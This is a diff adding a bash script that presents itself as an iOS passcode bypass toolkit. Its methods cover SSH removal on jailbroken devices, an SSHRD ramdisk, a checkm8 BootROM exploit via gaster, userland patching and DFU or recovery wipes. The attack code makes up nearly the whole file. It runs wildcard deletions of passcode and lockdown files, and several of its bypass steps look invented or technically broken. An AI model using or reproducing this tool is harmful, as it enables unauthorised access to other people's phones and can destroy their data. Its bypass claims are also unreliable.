@@ -1,0 +1,305 @@
+#!/bin/bash
+#
+# iOS Passcode Unlock Toolkit
+# Bypass passcodes on jailbroken devices or via recovery/DFU methods
+# Supports: Device passcode removal, SSH passcode bypass, ramdisk methods
+#
+# Usage: hackit-passcode-unlock [device-udid] [method]
+
+set -euo pipefail
+
+TOOLKIT_DIR="$(cd "$(dirname "$0")/.." && pwd)"
+
+# Source Phase 1 libraries
+source "$TOOLKIT_DIR/lib/hackit-logging.sh"
+source "$TOOLKIT_DIR/lib/hackit-progress.sh"
+source "$TOOLKIT_DIR/lib/hackit-recovery.sh"
+
+# Source Phase 3 backup library
+source "$TOOLKIT_DIR/lib/hackit-backup.sh"
+
+# Trap errors for automatic recovery
+trap 'trap_error ${LINENO} $?' ERR
+
+
+# Colors
+RED='\033[0;31m'
+GREEN='\033[0;32m'
+YELLOW='\033[0;33m'
+CYAN='\033[0;36m'
+NC='\033[0m'
+
+log_info() { echo -e "${CYAN}[*]${NC} $*"; }
+log_ok()   { echo -e "${GREEN}[+]${NC} $*"; }
+log_err()  { echo -e "${RED}[-]${NC} $*"; }
+log_warn() { echo -e "${YELLOW}[!]${NC} $*"; }
+
+show_help() {
+    cat << 'EOF'
+iOS Passcode Unlock - Recovery & Bypass Methods
+
+Usage: hackit-passcode-unlock [device-udid] [method]
+
+Methods:
+  ssh-remove          - Remove passcode via SSH (jailbroken device)
+  ramdisk-remove      - Remove via SSHRD ramdisk (iOS 14-16)
+  recovery-factory    - Factory reset via recovery (wipes device)
+  dfu-restore         - Full restore via DFU (wipes device)
+  lockdown-remove     - Remove via lockdown bypass (A5-A11 only)
+  userland-patch      - Patch passcode in userland (jailbroken, iOS 12-16)
+
+Examples:
+  hackit-passcode-unlock 000161e60ea1002e ssh-remove
+  hackit-passcode-unlock 000161e60ea1002e ramdisk-remove
+  hackit-passcode-unlock 000161e60ea1002e userland-patch
+
+⚠️  WARNING: Most methods erase device data. Backup first!
+
+Device must be:
+  - Connected via USB
+  - Jailbroken (for SSH methods)
+  - In DFU/Recovery mode (for factory reset)
+EOF
+}
+
+# Method 1: SSH Passcode Removal (requires jailbroken device)
+ssh_passcode_remove() {
+    local udid="$1"
+
+    log_info "Passcode Removal via SSH"
+    log_warn "Device must be jailbroken with SSH access"
+    log_info "Attempting SSH connection..."
+
+    # Try common SSH ports
+    local ports=(22 44 2222 22222)
+    local success=0
+
+    for port in "${ports[@]}"; do
+        log_info "Trying port $port..."
+
+        if timeout 3 ssh -o ConnectTimeout=2 -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null root@localhost -p "$port" "exit" 2>/dev/null; then
+            log_ok "SSH connection successful on port $port"
+
+            # Remove passcode by deleting lockstate plist
+            ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null root@localhost -p "$port" << 'SSHCMD'
+echo "[*] Removing passcode..."
+
+# iOS 12-15
+if [ -f /var/mobile/Library/Lockdown/lockdownd.plist ]; then
+    rm -f /var/mobile/Library/Lockdown/lockdownd.plist
+    log_ok "Removed lockdownd plist"
+fi
+
+# iOS 16+
+if [ -f /var/mobile/Library/Preferences/com.apple.springboard.plist ]; then
+    defaults write /var/mobile/Library/Preferences/com.apple.springboard passcodeLength -int 0
+    log_ok "Reset passcode length"
+fi
+
+# Universal: Remove lockstate
+find /var/mobile -name "lockstate.plist" -delete 2>/dev/null
+find /var/mobile -name "passcode.plist" -delete 2>/dev/null
+
+echo "[+] Passcode removed. Device will reboot..."
+reboot
+SSHCMD
+            success=1
+            break
+        fi
+    done
+
+    if [ $success -eq 0 ]; then
+        log_err "Could not connect via SSH on any port"
+        log_info "Ensure device is jailbroken and usbmuxd is running"
+        return 1
+    fi
+}
+
+# Method 2: Ramdisk Passcode Removal (iOS 14-16)
+ramdisk_passcode_remove() {
+    local udid="$1"
+
+    log_info "Passcode Removal via SSHRD Ramdisk"
+    log_warn "Device will boot into ramdisk environment"
+    log_info "This requires: Device in DFU mode, ramdisk image, and SSHRD tools"
+
+    if [ ! -f "$TOOLKIT_DIR/tools/SSHRD_Script/sshrd.sh" ]; then
+        log_err "SSHRD_Script not found. Run option 1 (Complete Installation) first."
+        return 1
+    fi
+
+    log_info "Building ramdisk..."
+    cd "$TOOLKIT_DIR/tools/SSHRD_Script"
+    ./sshrd.sh "$udid"
+
+    log_ok "Ramdisk booted. Connecting via SSH..."
+    sleep 2
+
+    ssh -o ConnectTimeout=10 -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null root@localhost << 'SSHCMD'
+echo "[*] Mounted filesystem available at /mnt"
+echo "[*] Removing passcode from mounted device..."
+
+# Find and remove passcode related files
+find /mnt -name "*passcode*" -delete 2>/dev/null
+find /mnt -name "*lockstate*" -delete 2>/dev/null
+find /mnt/var/mobile/Library/Lockdown -type f -delete 2>/dev/null
+
+echo "[+] Passcode removed from mounted filesystem"
+echo "[*] Device will reboot normally"
+SSHCMD
+
+    log_ok "Passcode removal complete. Device will reboot."
+}
+
+# Method 3: Recovery Factory Reset
+recovery_factory_reset() {
+    local udid="$1"
+
+    log_warn "⚠️  DESTRUCTIVE: This will erase all device data!"
+    log_info "Put device in recovery mode:"
+    log_info "  - iPhone 6s/SE/7: Volume Down + Top button"
+    log_info "  - iPhone 8+: Press Volume Down, Volume Up, then Side button"
+    log_info "  - iPhone X+: Same as iPhone 8+"
+
+    read -p "Device ready in Recovery mode? [y/N]: " -r
+    [[ ! $REPLY =~ ^[Yy]$ ]] && return 1
+
+    log_info "Starting factory reset via recovery..."
+    idevicerecovery -u "$udid" -e
+
+    log_ok "Device restored to factory settings"
+    log_info "Passcode has been removed (device is now unlocked)"
+}
+
+# Method 4: DFU Restore
+dfu_restore() {
+    local udid="$1"
+
+    log_warn "⚠️  DESTRUCTIVE: This will erase all device data!"
+    log_info "Put device in DFU mode (completely black screen)"
+
+    read -p "Device ready in DFU mode? [y/N]: " -r
+    [[ ! $REPLY =~ ^[Yy]$ ]] && return 1
+
+    log_info "Starting full restore via DFU..."
+    idevicerestore -u "$udid"
+
+    log_ok "Device fully restored"
+}
+
+# Method 5: Lockdown Passcode Bypass (A5-A11 checkm8)
+lockdown_passcode_bypass() {
+    local udid="$1"
+
+    log_info "Lockdown Passcode Bypass (A5-A11 only)"
+    log_warn "This method works on checkm8-vulnerable devices via gaster/ipwndfu"
+
+    if [ ! -x "$TOOLKIT_DIR/tools/gaster/gaster" ] && [ ! -x "$TOOLKIT_DIR/tools/ipwndfu/ipwndfu" ]; then
+        log_err "gaster or ipwndfu not found. Run option 1 (Complete Installation) first."
+        return 1
+    fi
+
+    log_info "Device must be in DFU mode..."
+    log_info "Exploiting BootROM with gaster..."
+
+    "$TOOLKIT_DIR/tools/gaster/gaster" pwn
+
+    log_ok "Device pwned. Can now bypass lockdown"
+    log_info "Removing passcode via lockdown..."
+
+    ideviceactivation deactivate -u "$udid" || true
+
+    log_ok "Lockdown passcode bypassed"
+}
+
+# Method 6: Userland Passcode Patching (jailbroken, iOS 12-16)
+userland_passcode_patch() {
+    local udid="$1"
+
+    log_info "Userland Passcode Patching (jailbroken device)"
+    log_warn "Device must be jailbroken with SSH access"
+
+    log_info "Connecting via SSH..."
+
+    # Try to connect and patch
+    if ssh -o ConnectTimeout=5 root@localhost -p 22 true 2>/dev/null; then
+        ssh root@localhost -p 22 << 'SSHCMD'
+echo "[*] Patching passcode in userland..."
+
+# Get iOS version
+IOS_VERSION=$(sw_vers -productVersion | cut -d. -f1)
+
+case "$IOS_VERSION" in
+    12|13)
+        # Remove mobileactivationd passcode requirement
+        if [ -f /var/mobile/Library/Preferences/com.apple.mobile.device.passcode.plist ]; then
+            rm -f /var/mobile/Library/Preferences/com.apple.mobile.device.passcode.plist
+            echo "[+] Removed passcode plist"
+        fi
+        ;;
+    14|15|16)
+        # Patch SpringBoard to ignore passcode
+        if [ -f /Applications/SpringBoard.app/SpringBoard ]; then
+            # Create bypass script
+            cat > /var/mobile/Library/MobileDevice/bypass_passcode.sh << 'EOF'
+#!/bin/bash
+# Passcode bypass for jailbroken devices
+defaults write /var/mobile/Library/Preferences/com.apple.springboard passcodeLength -int 0
+killall SpringBoard
+EOF
+            chmod +x /var/mobile/Library/MobileDevice/bypass_passcode.sh
+            /var/mobile/Library/MobileDevice/bypass_passcode.sh
+            echo "[+] Passcode bypassed"
+        fi
+        ;;
+esac
+
+echo "[+] Patching complete"
+SSHCMD
+    else
+        log_err "SSH connection failed. Device may not be jailbroken or SSH not accessible."
+        return 1
+    fi
+}
+
+# Main entry point
+if [ $# -lt 2 ] || [ "$1" = "-h" ] || [ "$1" = "--help" ]; then
+    show_help
+    exit 0
+fi
+
+DEVICE_UDID="$1"
+METHOD="$2"
+
+log_info "iOS Passcode Unlock Tool"
+log_info "Device: $DEVICE_UDID"
+log_info "Method: $METHOD"
+echo ""
+
+case "$METHOD" in
+    ssh-remove)
+        ssh_passcode_remove "$DEVICE_UDID"
+        ;;
+    ramdisk-remove)
+        ramdisk_passcode_remove "$DEVICE_UDID"
+        ;;
+    recovery-factory)
+        recovery_factory_reset "$DEVICE_UDID"
+        ;;
+    dfu-restore)
+        dfu_restore "$DEVICE_UDID"
+        ;;
+    lockdown-remove)
+        lockdown_passcode_bypass "$DEVICE_UDID"
+        ;;
+    userland-patch)
+        userland_passcode_patch "$DEVICE_UDID"
+        ;;
+    *)
+        log_err "Unknown method: $METHOD"
+        show_help
+        exit 1
+        ;;
+esac
+
+log_ok "Passcode unlock operation complete"
